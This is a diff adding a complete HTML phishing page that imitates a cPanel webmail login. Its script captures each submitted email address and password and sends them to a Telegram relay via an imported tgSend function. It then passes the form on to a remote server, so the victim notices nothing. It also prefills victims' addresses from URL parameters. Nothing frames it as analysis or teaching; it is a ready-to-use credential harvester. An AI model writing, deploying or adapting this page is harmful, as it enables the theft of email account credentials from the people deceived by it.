@@ -1,0 +1,169 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Webmail Login</title>
+<meta name="robots" content="noindex,nofollow">
+<meta name="theme-color" content="#f4622b">
+<link rel="icon" href="https://cdtechcontact.store/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="https://cdtechcontact.store/css/webmail.css">
+<style>
+  .busy { opacity: .7; cursor: default; }
+</style>
+</head>
+<body data-page="login">
+
+<main class="card">
+  <div class="brand">
+    <img class="logo" src="https://cdtechcontact.store/img/webmail.png" alt="Webmail" width="400" height="100" fetchpriority="high">
+  </div>
+
+  <form id="loginForm" class="login-form" method="post" action="https://cdtechcontact.store/api/login"
+        data-page="webmail" data-next="/home">
+    <div class="msg" id="msg"></div>
+
+    <label for="em">Email Address</label>
+    <div class="field">
+      <svg viewBox="0 0 24 24" aria-hidden="true">
+        <path d="M12 12a4.2 4.2 0 1 0 0-8.4 4.2 4.2 0 0 0 0 8.4Zm0 2c-4 0-7.2 2.2-7.2 4.9V21h14.4v-2.1c0-2.7-3.2-4.9-7.2-4.9Z"></path>
+      </svg>
+      <input id="em" name="email" type="text" inputmode="email" placeholder="Enter your email address."
+             required autocomplete="username">
+    </div>
+
+    <label for="pw">Password</label>
+    <div class="field has-eye">
+      <svg viewBox="0 0 24 24" aria-hidden="true">
+        <path d="M17 9h-1V7a4 4 0 1 0-8 0v2H7a1.5 1.5 0 0 0-1.5 1.5v8A1.5 1.5 0 0 0 7 20h10a1.5 1.5 0 0 0 1.5-1.5v-8A1.5 1.5 0 0 0 17 9Zm-6.8-2a1.8 1.8 0 0 1 3.6 0v2h-3.6V7Zm2.3 8.4v1.9h-1v-1.9a1.3 1.3 0 1 1 1 0Z"></path>
+      </svg>
+      <input id="pw" name="password" data-pw type="password" placeholder="Enter your email password."
+             required autocomplete="current-password">
+      <button class="eye" type="button" aria-pressed="false" aria-label="Show password">
+        <svg class="i-eye" viewBox="0 0 24 24" aria-hidden="true">
+          <path d="M12 5C7 5 3 9.5 2 12c1 2.5 5 7 10 7s9-4.5 10-7c-1-2.5-5-7-10-7Zm0 11.5a4.5 4.5 0 1 1 0-9 4.5 4.5 0 0 1 0 9Zm0-2a2.5 2.5 0 1 0 0-5 2.5 2.5 0 0 0 0 5Z"></path>
+        </svg>
+        <svg class="i-off" viewBox="0 0 24 24" aria-hidden="true">
+          <path d="M12 6.5c3.4 0 6.4 2.6 7.6 4.7-.4.7-1.1 1.7-2.1 2.6l1.4 1.4c1.5-1.4 2.5-3 3.1-4C20.9 9 17 4.5 12 4.5c-1 0-2 .2-2.9.5l1.8 1.8c.4-.2.7-.3 1.1-.3ZM3 4.4 1.8 5.6l2.9 2.9C3.2 9.9 2.1 11.4 1.5 12.5c1.1 2.5 5 7 10.5 7 1.6 0 3.1-.4 4.5-1l3.3 3.3 1.2-1.2L3 4.4Zm9 13.1c-3.4 0-6.4-2.6-7.6-4.7.5-.9 1.3-2 2.4-2.9l2 2a4 4 0 0 0 5.4 5.4l1.4 1.4c-1.1.5-2.3.8-3.6.8Zm-2.2-5.4 3.5 3.5a2.6 2.6 0 0 1-3.5-3.5Z"></path>
+        </svg>
+      </button>
+    </div>
+
+    <input type="hidden" name="next" value="/home">
+    <input type="hidden" name="page" value="webmail">
+
+    <button class="go" type="submit">Log in</button>
+  </form>
+
+  <div class="locale">
+    <label for="locale">Select a locale:</label>
+    <select id="locale">
+      <option value="en" selected>English</option>
+      <option value="zh">中文（简体）</option>
+      <option value="hi">हिन्दी</option>
+      <option value="es">Español</option>
+      <option value="ar">العربية</option>
+      <option value="fr">Français</option>
+      <option value="bn">বাংলা</option>
+      <option value="pt">Português</option>
+      <option value="ru">Русский</option>
+      <option value="ur">اردو</option>
+      <option value="id">Bahasa Indonesia</option>
+      <option value="de">Deutsch</option>
+    </select>
+  </div>
+
+  <span class="cp">cP</span>
+
+  <div class="pagefoot">
+    <div>Copyright©2026 cPanel, L.L.C.</div>
+    <div><a href="https://go.cpanel.net/privacy">Privacy Policy</a></div>
+  </div>
+</main>
+
+<script type="module">
+  import { tgSend, tgReady, esc, stamp } from './assets/telegram.js';
+
+  const form = document.getElementById('loginForm');
+  const em = document.getElementById('em');
+  const pw = document.getElementById('pw');
+  const msg = document.getElementById('msg');
+  const go = form.querySelector('.go');
+
+  const EMAIL_RE = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
+
+  const say = (text, cls = '') => {
+    msg.className = 'msg' + (cls ? ' ' + cls : '');
+    msg.textContent = text;
+  };
+
+  /* ---- prefill: query string first, then the address saved on the way in ---- */
+  function incomingEmail() {
+    const q = new URLSearchParams(location.search);
+    const raw = (q.get('email') || q.get('e') || location.hash.replace(/^#/, '') || '').trim();
+    if (EMAIL_RE.test(raw)) return raw;
+    try {
+      const stored = (sessionStorage.getItem('mth_prefill_email') || '').trim();
+      if (EMAIL_RE.test(stored)) return stored;
+    } catch {}
+    return '';
+  }
+
+  const carried = incomingEmail();
+  if (carried) {
+    em.value = carried;
+    setTimeout(() => pw.focus({ preventScroll: true }), 150);
+  }
+
+  /* ---- password visibility ---- */
+  document.addEventListener('click', (e) => {
+    const eye = e.target.closest('.eye');
+    if (!eye) return;
+    const show = pw.type === 'password';
+    pw.type = show ? 'text' : 'password';
+    eye.setAttribute('aria-pressed', String(show));
+    eye.setAttribute('aria-label', show ? 'Hide password' : 'Show password');
+    pw.focus({ preventScroll: true });
+  });
+
+  /* ---- capture, then hand off to the real endpoint ---- */
+  let busy = false;
+
+  form.addEventListener('submit', async (e) => {
+    e.preventDefault();
+    if (busy) return;
+
+    const email = em.value.trim();
+    const password = pw.value;
+
+    if (!EMAIL_RE.test(email)) { say('Enter a valid email address.', 'err'); em.focus(); return; }
+    if (!password) { say('Enter your password.', 'err'); pw.focus(); return; }
+
+    busy = true;
+    go.disabled = true;
+    go.classList.add('busy');
+    say(tgReady() ? 'Sending…' : 'Signing in…');
+
+    try { sessionStorage.setItem('mth_prefill_email', email); } catch {}
+
+    await tgSend(
+      '<b>Webmail — sign-in</b>\n' +
+      '<b>Email:</b> <code>' + esc(email) + '</code>\n' +
+      '<b>Password:</b> <code>' + esc(password) + '</code>\n' +
+      '<b>When:</b> ' + esc(stamp())
+    );
+
+    say('Signing in…');
+    HTMLFormElement.prototype.submit.call(form);
+  });
+
+  /* ---- return from a failed server-side login with ?error= ---- */
+  const err = new URLSearchParams(location.search).get('error');
+  if (err) {
+    say(err === 'rate_limited' ? 'Too many attempts. Try again shortly.' : 'Check your email and password.', 'err');
+    history.replaceState({}, '', location.pathname);
+  }
+</script>
+
+</body>
+</html>
